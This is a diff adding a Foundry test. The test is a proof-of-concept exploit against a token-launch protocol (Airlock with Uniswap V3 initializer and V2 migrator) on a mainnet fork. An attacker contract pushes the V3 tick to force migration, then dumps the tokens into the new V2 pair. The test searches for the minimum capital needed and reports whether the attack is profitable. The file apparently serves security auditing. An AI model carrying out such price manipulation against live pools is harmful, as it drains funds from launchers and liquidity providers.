@@ -1,0 +1,415 @@
+// SPDX-License-Identifier: UNLICENSED
+pragma solidity ^0.8.24;
+
+import { Test } from "forge-std/Test.sol";
+
+import { IUniswapV3Factory } from "@v3-core/interfaces/IUniswapV3Factory.sol";
+import { IUniswapV3Pool } from "@v3-core/interfaces/IUniswapV3Pool.sol";
+import { ISwapRouter } from "@v3-periphery/interfaces/ISwapRouter.sol";
+import { TickMath } from "@v4-core/libraries/TickMath.sol";
+
+import { Airlock, CreateParams, ModuleState } from "src/Airlock.sol";
+import { TopUpDistributor } from "src/TopUpDistributor.sol";
+import { GovernanceFactory } from "src/governance/GovernanceFactory.sol";
+import {
+    InitData as V3InitData,
+    LockableUniswapV3Initializer,
+    PoolStatus as V3PoolStatus
+} from "src/initializers/LockableUniswapV3Initializer.sol";
+import { IGovernanceFactory } from "src/interfaces/IGovernanceFactory.sol";
+import { ILiquidityMigrator } from "src/interfaces/ILiquidityMigrator.sol";
+import { IPoolInitializer } from "src/interfaces/IPoolInitializer.sol";
+import { ITokenFactory } from "src/interfaces/ITokenFactory.sol";
+import { IUniswapV2Factory } from "src/interfaces/IUniswapV2Factory.sol";
+import { IUniswapV2Router02 } from "src/interfaces/IUniswapV2Router02.sol";
+import { UniswapV2MigratorSplit } from "src/migrators/UniswapV2MigratorSplit.sol";
+import { DopplerERC20V1Factory } from "src/tokens/DopplerERC20V1Factory.sol";
+import { BeneficiaryData } from "src/types/BeneficiaryData.sol";
+
+import { dopplerERC20V1FactoryData, predictDopplerERC20V1Address } from "test/shared/DopplerERC20V1FactoryHelper.sol";
+
+import {
+    UNISWAP_V2_FACTORY_MAINNET,
+    UNISWAP_V2_ROUTER_MAINNET,
+    UNISWAP_V3_FACTORY_MAINNET,
+    UNISWAP_V3_ROUTER_MAINNET,
+    WETH_MAINNET
+} from "test/shared/Addresses.sol";
+
+interface IERC20Minimal {
+    function balanceOf(address) external view returns (uint256);
+    function approve(address, uint256) external returns (bool);
+}
+
+interface IWETH9 is IERC20Minimal {
+    function deposit() external payable;
+}
+
+interface IUniswapV2PairMinimal {
+    function token0() external view returns (address);
+    function token1() external view returns (address);
+    function getReserves() external view returns (uint112 reserve0, uint112 reserve1, uint32 blockTimestampLast);
+}
+
+contract BestScenarioAttacker {
+    Airlock public immutable airlock;
+    address public immutable weth;
+    address public immutable v3Router;
+    address public immutable v2Router;
+
+    constructor(Airlock _airlock, address _weth, address _v3Router, address _v2Router) {
+        airlock = _airlock;
+        weth = _weth;
+        v3Router = _v3Router;
+        v2Router = _v2Router;
+    }
+
+    receive() external payable { }
+
+    function wrapETH() external payable {
+        IWETH9(weth).deposit{ value: msg.value }();
+    }
+
+    function moveV3Tick(
+        address asset,
+        uint24 fee,
+        bool isToken0,
+        int24 farTick,
+        int24 tickSpacing,
+        uint256 amountIn
+    ) public returns (uint256 assetOut) {
+        IERC20Minimal(weth).approve(v3Router, type(uint256).max);
+
+        int24 limitTick = isToken0 ? farTick + tickSpacing : farTick - tickSpacing;
+
+        assetOut = ISwapRouter(v3Router)
+            .exactInputSingle(
+                ISwapRouter.ExactInputSingleParams({
+                tokenIn: weth,
+                tokenOut: asset,
+                fee: fee,
+                recipient: address(this),
+                deadline: block.timestamp,
+                amountIn: amountIn,
+                amountOutMinimum: 0,
+                sqrtPriceLimitX96: TickMath.getSqrtPriceAtTick(limitTick)
+            })
+            );
+    }
+
+    function sellAllAssetToV2(address asset) public returns (uint256 wethOut) {
+        uint256 assetBalance = IERC20Minimal(asset).balanceOf(address(this));
+        IERC20Minimal(asset).approve(v2Router, type(uint256).max);
+
+        address[] memory path = new address[](2);
+        path[0] = asset;
+        path[1] = weth;
+
+        uint256 wethBefore = IERC20Minimal(weth).balanceOf(address(this));
+
+        IUniswapV2Router02(v2Router).swapExactTokensForTokens(assetBalance, 0, path, address(this), block.timestamp);
+
+        uint256 wethAfter = IERC20Minimal(weth).balanceOf(address(this));
+        wethOut = wethAfter - wethBefore;
+    }
+}
+
+contract V3BestScenarioProfitPoC is Test {
+    Airlock internal airlock;
+    DopplerERC20V1Factory internal tokenFactory;
+    GovernanceFactory internal governanceFactory;
+    LockableUniswapV3Initializer internal initializer;
+    TopUpDistributor internal topUpDistributor;
+    UniswapV2MigratorSplit internal v2Migrator;
+
+    uint24 internal constant V3_FEE = 3000;
+    int24 internal constant V3_TICK_SPACING = 60;
+    uint256 internal constant WAD = 1e18;
+
+    struct SetupData {
+        address asset;
+        address v3Pool;
+        address v2Pool;
+        int24 tickBefore;
+        int24 farTick;
+        bool isToken0;
+    }
+
+    function setUp() public {
+        vm.createSelectFork(vm.envString("ETH_MAINNET_RPC_URL"), 21_093_509);
+
+        airlock = new Airlock(address(this));
+        tokenFactory = new DopplerERC20V1Factory(address(airlock));
+        governanceFactory = new GovernanceFactory(address(airlock));
+
+        initializer = new LockableUniswapV3Initializer(address(airlock), IUniswapV3Factory(UNISWAP_V3_FACTORY_MAINNET));
+
+        topUpDistributor = new TopUpDistributor(address(airlock));
+
+        v2Migrator = new UniswapV2MigratorSplit(
+            address(airlock), IUniswapV2Factory(UNISWAP_V2_FACTORY_MAINNET), topUpDistributor, WETH_MAINNET
+        );
+
+        address[] memory modules = new address[](4);
+        modules[0] = address(tokenFactory);
+        modules[1] = address(governanceFactory);
+        modules[2] = address(initializer);
+        modules[3] = address(v2Migrator);
+
+        ModuleState[] memory states = new ModuleState[](4);
+        states[0] = ModuleState.TokenFactory;
+        states[1] = ModuleState.GovernanceFactory;
+        states[2] = ModuleState.PoolInitializer;
+        states[3] = ModuleState.LiquidityMigrator;
+
+        airlock.setModuleState(modules, states);
+    }
+
+    function test_bestScenario_reachMigrationAndMeasureProfit() public {
+        // Best valid scenario:
+        // - tiny supply
+        // - 99.9% sale
+        // - 0.1% tail, only to avoid zero-liquidity tail mint revert
+        // - one 60-tick band
+        uint256 initialSupply = 1 ether;
+        uint256 numTokensToSell = 1 ether;
+        uint256 maxCapital = 10 ether;
+        uint256 maxShareToBeSold = 999_000_000_000_000_000; // 99.9%
+
+        SetupData memory d =
+            _createBestScenarioPool(bytes32(uint256(999_999)), initialSupply, numTokensToSell, maxShareToBeSold);
+
+        emit log_named_address("asset", d.asset);
+        emit log_named_address("v3Pool", d.v3Pool);
+        emit log_named_address("v2Pool", d.v2Pool);
+        emit log_named_int("tickBefore", d.tickBefore);
+        emit log_named_int("farTick", d.farTick);
+        emit log_named_string("assetIsToken0", d.isToken0 ? "true" : "false");
+
+        BestScenarioAttacker attacker =
+            new BestScenarioAttacker(airlock, WETH_MAINNET, UNISWAP_V3_ROUTER_MAINNET, UNISWAP_V2_ROUTER_MAINNET);
+
+        vm.deal(address(attacker), maxCapital);
+        attacker.wrapETH{ value: maxCapital }();
+
+        (uint256 highBound, bool reachable) = _findWorkingHighOrZero(attacker, d, maxCapital);
+
+        emit log_named_decimal_uint("maxCapital_WETH", maxCapital, 18);
+
+        if (!reachable) {
+            emit log_named_string("REACHABLE_WITH_MAX_CAPITAL", "NO");
+
+            uint256 snap = vm.snapshotState();
+
+            try attacker.moveV3Tick(d.asset, V3_FEE, d.isToken0, d.farTick, V3_TICK_SPACING, maxCapital) {
+                (, int24 tickAtMax,,,,,) = IUniswapV3Pool(d.v3Pool).slot0();
+                emit log_named_int("tickReachableAtMaxCapital", tickAtMax);
+            } catch {
+                emit log_named_string("maxCapitalSwap", "REVERTED");
+            }
+
+            vm.revertToState(snap);
+
+            emit log_named_int("requiredFarTick", d.farTick);
+
+            fail("Best valid scenario still cannot reach migration tick");
+        }
+
+        emit log_named_string("REACHABLE_WITH_MAX_CAPITAL", "YES");
+
+        uint256 minimumInput = _findMinimumAmount(attacker, d, highBound);
+
+        emit log_named_uint("minimumInput_raw", minimumInput);
+        emit log_named_decimal_uint("minimumInput_WETH", minimumInput, 18);
+
+        vm.expectRevert();
+        airlock.migrate(d.asset);
+
+        uint256 wethStart = IERC20Minimal(WETH_MAINNET).balanceOf(address(attacker));
+        uint256 assetStart = IERC20Minimal(d.asset).balanceOf(address(attacker));
+
+        uint256 assetBought = attacker.moveV3Tick(d.asset, V3_FEE, d.isToken0, d.farTick, V3_TICK_SPACING, minimumInput);
+
+        uint256 wethAfterMove = IERC20Minimal(WETH_MAINNET).balanceOf(address(attacker));
+        uint256 actualWethSpent = wethStart - wethAfterMove;
+
+        (, int24 tickAfterMove,,,,,) = IUniswapV3Pool(d.v3Pool).slot0();
+
+        emit log_named_int("tickAfterMove", tickAfterMove);
+        emit log_named_decimal_uint("actualWethSpent_WETH", actualWethSpent, 18);
+        emit log_named_decimal_uint("assetBought", assetBought, 18);
+
+        if (d.isToken0) {
+            assertGe(tickAfterMove, d.farTick, "tick did not cross farTick");
+        } else {
+            assertLe(tickAfterMove, d.farTick, "tick did not cross farTick");
+        }
+
+        airlock.migrate(d.asset);
+
+        uint256 assetBeforeSell = IERC20Minimal(d.asset).balanceOf(address(attacker));
+
+        emit log_named_decimal_uint("attackerAssetBeforeV2Sell", assetBeforeSell, 18);
+
+        assertGt(assetBeforeSell, assetStart, "attacker did not acquire asset");
+
+        _logV2Reserves(d.v2Pool);
+
+        uint256 wethOutFromV2Sell = attacker.sellAllAssetToV2(d.asset);
+
+        uint256 wethEnd = IERC20Minimal(WETH_MAINNET).balanceOf(address(attacker));
+        uint256 assetEnd = IERC20Minimal(d.asset).balanceOf(address(attacker));
+
+        int256 pnl = int256(wethEnd) - int256(wethStart);
+
+        emit log_named_decimal_uint("wethOutFromV2Sell", wethOutFromV2Sell, 18);
+        emit log_named_decimal_uint("wethStart", wethStart, 18);
+        emit log_named_decimal_uint("wethEnd", wethEnd, 18);
+        emit log_named_int("FINAL_PNL_RAW", pnl);
+
+        if (pnl > 0) {
+            emit log_named_string("PROFITABLE", "YES");
+            emit log_named_decimal_uint("profit_WETH", uint256(pnl), 18);
+        } else {
+            emit log_named_string("PROFITABLE", "NO");
+            emit log_named_decimal_uint("loss_WETH", uint256(-pnl), 18);
+        }
+
+        assertEq(assetEnd, 0, "attacker should have sold all asset");
+    }
+
+    function _createBestScenarioPool(
+        bytes32 salt,
+        uint256 initialSupply,
+        uint256 numTokensToSell,
+        uint256 maxShareToBeSold
+    ) internal returns (SetupData memory d) {
+        address predictedAsset = predictDopplerERC20V1Address(tokenFactory, salt);
+
+        CreateParams memory params = CreateParams({
+            initialSupply: initialSupply,
+            numTokensToSell: numTokensToSell,
+            numeraire: WETH_MAINNET,
+            tokenFactory: ITokenFactory(tokenFactory),
+            tokenFactoryData: dopplerERC20V1FactoryData(
+                "Best Scenario Profit PoC", "BSP", "TOKEN_URI", 0, 0, address(0), new address[](0)
+            ),
+            governanceFactory: IGovernanceFactory(governanceFactory),
+            governanceFactoryData: abi.encode("Best Scenario Profit PoC", 7200, 50_400, 0),
+            poolInitializer: IPoolInitializer(initializer),
+            poolInitializerData: abi.encode(
+                V3InitData({
+                    fee: V3_FEE,
+                    tickLower: -60,
+                    tickUpper: 0,
+                    numPositions: 1,
+                    maxShareToBeSold: maxShareToBeSold,
+                    beneficiaries: new BeneficiaryData[](0)
+                })
+            ),
+            liquidityMigrator: ILiquidityMigrator(v2Migrator),
+            liquidityMigratorData: abi.encode(address(0), uint256(0)),
+            integrator: address(0),
+            salt: salt
+        });
+
+        (address asset, address v3Pool,,,) = airlock.create(params);
+        require(asset == predictedAsset, "asset mismatch");
+
+        address v2Pool = IUniswapV2Factory(UNISWAP_V2_FACTORY_MAINNET).getPair(asset, WETH_MAINNET);
+        require(v2Pool != address(0), "v2 pool not created");
+
+        (, int24 tickBefore,,,,,) = IUniswapV3Pool(v3Pool).slot0();
+
+        (address stateAsset, address stateNumeraire, int24 tickLower, int24 tickUpper,,, V3PoolStatus status) =
+            initializer.getState(v3Pool);
+
+        require(stateAsset == asset, "bad state asset");
+        require(stateNumeraire == WETH_MAINNET, "bad state numeraire");
+        require(status == V3PoolStatus.Initialized, "pool not initialized");
+
+        bool isToken0 = asset == IUniswapV3Pool(v3Pool).token0();
+        int24 farTick = isToken0 ? tickUpper : tickLower;
+
+        d = SetupData({
+            asset: asset, v3Pool: v3Pool, v2Pool: v2Pool, tickBefore: tickBefore, farTick: farTick, isToken0: isToken0
+        });
+    }
+
+    function _findWorkingHighOrZero(
+        BestScenarioAttacker attacker,
+        SetupData memory d,
+        uint256 maxCapital
+    ) internal returns (uint256 high, bool reachable) {
+        high = 1 wei;
+
+        for (uint256 i; i < 256; ++i) {
+            if (_movesPastFarTick(attacker, d, high)) {
+                return (high, true);
+            }
+
+            if (high > maxCapital / 2) {
+                return (0, false);
+            }
+
+            high *= 2;
+        }
+
+        return (0, false);
+    }
+
+    function _findMinimumAmount(
+        BestScenarioAttacker attacker,
+        SetupData memory d,
+        uint256 highBound
+    ) internal returns (uint256 minimumAmount) {
+        uint256 low = 1;
+        uint256 high = highBound;
+
+        for (uint256 i; i < 160; ++i) {
+            uint256 mid = (low + high) / 2;
+
+            if (_movesPastFarTick(attacker, d, mid)) {
+                high = mid;
+            } else {
+                low = mid + 1;
+            }
+        }
+
+        return high;
+    }
+
+    function _movesPastFarTick(
+        BestScenarioAttacker attacker,
+        SetupData memory d,
+        uint256 amountIn
+    ) internal returns (bool) {
+        uint256 snap = vm.snapshotState();
+
+        try attacker.moveV3Tick(d.asset, V3_FEE, d.isToken0, d.farTick, V3_TICK_SPACING, amountIn) {
+            (, int24 tickAfter,,,,,) = IUniswapV3Pool(d.v3Pool).slot0();
+
+            vm.revertToState(snap);
+
+            if (d.isToken0) {
+                return tickAfter >= d.farTick;
+            } else {
+                return tickAfter <= d.farTick;
+            }
+        } catch {
+            vm.revertToState(snap);
+            return false;
+        }
+    }
+
+    function _logV2Reserves(address v2Pool) internal {
+        IUniswapV2PairMinimal pair = IUniswapV2PairMinimal(v2Pool);
+
+        (uint112 reserve0, uint112 reserve1,) = pair.getReserves();
+
+        emit log_named_address("v2Token0", pair.token0());
+        emit log_named_address("v2Token1", pair.token1());
+        emit log_named_uint("v2Reserve0_raw", uint256(reserve0));
+        emit log_named_uint("v2Reserve1_raw", uint256(reserve1));
+    }
+}
